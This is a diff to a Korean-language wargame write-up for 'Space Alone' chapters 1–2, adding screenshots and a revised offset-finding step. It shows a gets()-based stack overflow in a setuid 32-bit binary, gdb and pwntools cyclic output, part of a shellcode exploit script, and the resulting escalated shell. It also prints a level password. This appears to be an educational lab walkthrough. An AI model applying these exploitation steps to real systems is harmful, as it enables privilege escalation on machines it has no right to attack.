@@ -45,6 +45,8 @@ summary: "LOB를 Ubuntu 22.04로 포팅한 워게임 Space Alone의 Chapter 1(Ba
 -rw-r--r--  1 Decoding_for_Escape  ...     37  .TOP_SECRET   # 다음 비번(37바이트)
 ```
 
+![Chapter 1 홈 디렉터리: MV가 setuid(-rwsr-xr-x)이고 소유자·.TOP_SECRET이 다음 계정(Decoding_for_Escape)이다](/writeups/sa-ch1-files.png)
+
 세 가지 단서로 공격 구도가 바로 읽힌다.
 
 1. `MV`에 붙은 `s`(setuid) → 실행하면 `Decoding_for_Escape` 권한으로 돈다 = 권한 상승 통로.
@@ -58,6 +60,8 @@ $ cat .TOP_SECRET
 Password for chapter2
 # simple_bof
 ```
+
+![튜토리얼이라 .TOP_SECRET이 월드 리더블로 열려 Chapter 2 비번이 그대로 보인다](/writeups/sa-ch1-topsecret.png)
 
 구조(바이너리 / 비번 파일 / `next`)를 익히라고 비번을 공개해둔 것. `# simple_bof`로 바로 넘어갔다.
 
@@ -94,6 +98,8 @@ Password: simple_bof      # 입력은 화면에 안 보임
 - **다음 계정:** `Breaking_Through_for_Survival`
 - **바이너리:** `File_Decoder` (setuid, i386 32비트)
 
+![Chapter 2 홈: File_Decoder가 setuid이고 소유자·.Real_Top_Secret이 다음 계정(Breaking_Through_for_Survival)이다](/writeups/sa-ch2-files.png)
+
 ### 소스 분석
 
 ```c
@@ -110,6 +116,8 @@ int main() {
     }
 }
 ```
+
+![File_Decoder.c의 main: gets(serial)로 입력을 받고 strlen==29·strcmp 통과 시 print_file() 호출](/writeups/sa-ch2-source.png)
 
 취약점이 세 겹으로 겹쳐 있다.
 
@@ -132,17 +140,28 @@ Stack:    Executable
 RWX:      Has RWX segments
 ```
 
+![pwn checksec 결과: No canary, No PIE, Stack Executable, Has RWX segments](/writeups/sa-ch2-checksec.png)
+
 카나리 없음, PIE 없음(주소 고정), 스택 실행 가능. 셸코드를 스택에 올려 실행하는 고전적 방식이 성립한다. `ASLR`도 꺼져 있어서(`randomize_va_space = 0`) 스택 주소가 고정이다.
 
 ### offset 찾기
 
-`'A'*268 + 'BBBB'` 형태로 입력을 주고 크래시 시점의 EIP를 확인했다. 단, **원본은 setuid라 gdb가 안 붙으니** 복사본으로 측정(이 함정은 뒤에서 자세히).
+pwntools `cyclic(400)`으로 고유 패턴을 입력에 넣고, 크래시 시점의 EIP에 들어간 4바이트를 `cyclic -l`로 역산해 오프셋을 찾았다. 단, **원본은 setuid라 gdb가 안 붙으니**(이 함정은 뒤에서 자세히) `cp`로 뜬 복사본 `/tmp/fd`로 측정했다. `nm`으로 `print_file` 주소(`0x080492b7`)도 함께 확인.
 
 ```
-EIP  0x42424242 ('BBBB')
+$ cp File_Decoder /tmp/fd
+$ nm File_Decoder | grep -w print_file
+080492b7 T print_file
+$ gdb -q /tmp/fd
+pwndbg> run < /tmp/pat          # /tmp/pat = cyclic(400)
+Program received signal SIGSEGV
+ EIP  0x63616172 ('raac')       # 패턴이 EIP에 그대로 → 리턴 주소 장악
+ ESP  0xffffd4e0
 ```
 
-리턴 주소까지 오프셋 = **268**. 리턴 주소 장악 확인.
+EIP에 패턴(`raac`)이 떨어졌다 = 리턴 주소 완전 장악. 역산하면 **오프셋 268**이다.
+
+![복사본 /tmp/fd를 gdb로 실행, cyclic 패턴이 EIP(raac)에 그대로 들어가 리턴 주소 장악을 확인했다](/writeups/sa-ch2-cyclic-crash.png)
 
 ### 삽질 1 — 주소를 잘못 찍었다
 
@@ -168,6 +187,8 @@ Cannot access memory at address 0x8049160
 x/8wx $esp
 0xffffd550:  Cannot access memory at address 0xffffd550
 ```
+
+![setuid 원본을 gdb로 실행하면 /proc/PID/mem Permission denied로 레지스터·스택을 읽지 못한다](/writeups/sa-ch2-gdb-setuid-fail.png)
 
 **setuid 바이너리는 보안상 ptrace/디버깅이 제한**된다. 그래서 그동안의 모든 gdb 측정이 무의미했던 것. 복사본(`cp`하면 setuid 비트가 떨어진다)으로만 디버깅이 됐는데, 이번엔 또 다른 함정이 있었다.
 
@@ -213,15 +234,16 @@ p.sendlineafter(b'Serial Number: ', payload)
 p.interactive()
 ```
 
-`151 + 25 + 80 + 12 = 268` 바이트 뒤에 리턴 주소가 놓인다. 실행하면:
+`151 + 25 + 80 + 12 = 268` 바이트 뒤에 리턴 주소가 놓인다. 실행하면 셸이 뜬다:
 
 ```
 $ id
-uid=...(Decoding_for_Escape) euid=...(Breaking_Through_for_Survival) ...
-$ status      # Chapter 3 비번 확인
+uid=503(Breaking_Through_for_Survival) gid=502(Decoding_for_Escape) groups=502(Decoding_for_Escape)
 ```
 
-셸이 떴고 euid가 다음 계정이다. `.Real_Top_Secret`을 읽어 **Chapter 3로 진입**했다.
+![sol.py 실행 → 셸 획득. id가 Breaking_Through_for_Survival(uid 503)로 상승했다](/writeups/sa-ch2-shell.png)
+
+uid가 다음 계정 `Breaking_Through_for_Survival`로 상승했다. 이어서 `status`로 `.Real_Top_Secret`에 담긴 Chapter 3 비번을 확인해 **Chapter 3로 진입**했다. (다음 챕터 비번은 스포일러라 생략.)
 
 ---
 
